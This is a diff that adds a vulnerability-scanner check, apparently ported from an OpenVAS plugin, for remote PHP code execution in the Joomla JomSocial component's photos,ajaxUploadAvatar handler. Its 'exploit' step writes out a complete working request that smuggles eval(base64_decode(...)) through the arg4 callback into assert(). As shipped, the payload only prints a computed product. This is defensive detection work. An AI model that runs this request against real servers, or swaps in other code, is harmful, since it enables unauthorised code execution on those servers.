@@ -1,0 +1,117 @@
+# Joomla! JomSocial 2.6 photos,ajaxUploadAvatar PHP code execution (no CVE)
+#
+# The JomSocial component passes a JSON callback taken from the arg4 request parameter to assert(), so
+# ["CStringHelper","escape","<php code>"] runs the code on the server.
+#
+# Detection (QoD 97, intrusive: one PHP expression is evaluated, nothing is written), under the web root and /joomla:
+#   1. POST option=com_community&view=frontpage returns a form token (32 hex characters) and a session cookie.
+#   2. The NVT's task=azrul_ajax&func=photos,ajaxUploadAvatar request carries the code `echo A*B;` for two random
+#      integers instead of phpinfo(); the reply must contain the product A*B, which only a server that ran the code
+#      can print.
+#
+# Ported from OpenVAS/Greenbone NASL 2014/gb_joomla_jomsocial_02_14.nasl (GPL-2.0-only)
+# (OID 1.3.6.1.4.1.25623.1.0.103906); improvement: a computed marker replaces phpinfo().
+uid: 91b4f6d3-0c2e-4a78-b5d1-e83a72c9f046
+name: "Joomla! JomSocial photos ajaxUploadAvatar PHP code execution"
+description: |
+  The JomSocial component for Joomla! evaluates a callback supplied in the arg4 parameter of its
+  photos,ajaxUploadAvatar AJAX handler, so a request can run PHP code on the server.
+
+  This check fetches a form token and session cookie from the component front page under the web root and /joomla,
+  then sends the handler request with the PHP expression `echo A*B;` for two random integers. The finding is reported
+  when the reply holds the product, which proves the code ran. Nothing is written on the server.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [joomla, jomsocial, rce, php, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.exploit-db.com/search?q=jomsocial"
+  # OpenVAS/Greenbone NASL 2014/gb_joomla_jomsocial_02_14.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let a = rand_int(10000, 99999);
+      let b = rand_int(10000, 99999);
+      let code = "echo " + a + "*" + b + ";";
+      let enc = str_replace(str_replace(str_replace(base64_encode(code), "+", "%2B"), "/", "%2F"), "=", "%3D");
+      #{ prod: "" + (a * b), enc: enc }
+    store_as: g
+
+  - id: init-front
+    action: set_var
+    var_name: front
+    var_value: {status: 0, body: "", headers: {}}
+    loop:
+      var: dir
+      over: ["", "/joomla"]
+
+  - id: init-ex
+    action: set_var
+    var_name: ex
+    var_value: {status: 0, body: ""}
+
+  - id: fetch-front
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "{{dir}}/"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "option=com_community&view=frontpage"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: front
+
+  - id: session
+    action: script
+    code: |
+      let b = if type_of(front.body) == "string" { front.body } else { "" };
+      let m = eregmatch("<input type=\"hidden\" name=\"([a-f0-9]{32})\" value=\"1\"", b);
+      let c = if type_of(front.headers) == "map" && "set-cookie" in front.headers { front.headers["set-cookie"] } else { "" };
+      let ck = if c != "" { split(c, ";")[0] } else { "" };
+      #{ ok: m.len() > 1 && ck != "", tok: if m.len() > 1 { m[1] } else { "" }, cookie: ck }
+    store_as: s
+
+  - id: exploit
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "{{dir}}/"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+      Cookie: "{{s.cookie}}"
+    body: "option=community&no_html=1&task=azrul_ajax&func=photos,ajaxUploadAvatar&{{s.tok}}=1&arg2=[\"_d_\",\"Event\"]&arg3=[\"_d_\",\"374\"]&arg4=[\"_d_\",\"%7B%22call%22%3A%5B%22CStringHelper%22%2C%22escape%22%2C%20%22%40exit%28%40eval%28%40base64_decode%28%27{{g.enc}}%27%29%29%29%3B%22%2C%22assert%22%5D%7D\"]"
+    condition: "s.ok"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: ex
+
+  - id: check
+    action: script
+    code: |
+      let b = if type_of(ex.body) == "string" { ex.body } else { "" };
+      #{ ok: s.ok && ex.status == 200 && stridx(b, g.prod) >= 0 }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Joomla! JomSocial photos ajaxUploadAvatar PHP code execution"
+        description: "The JomSocial AJAX handler evaluated a PHP expression supplied in arg4 and returned its computed result."
+        remediation: "Update JomSocial to a release that fixes the ajaxUploadAvatar handler."
+        confidence_delta: 0.70
+        qod: 97
+        evidence: "POST {{dir}}/ with the photos,ajaxUploadAvatar handler returned the computed value {{g.prod}}"
+      stop: true
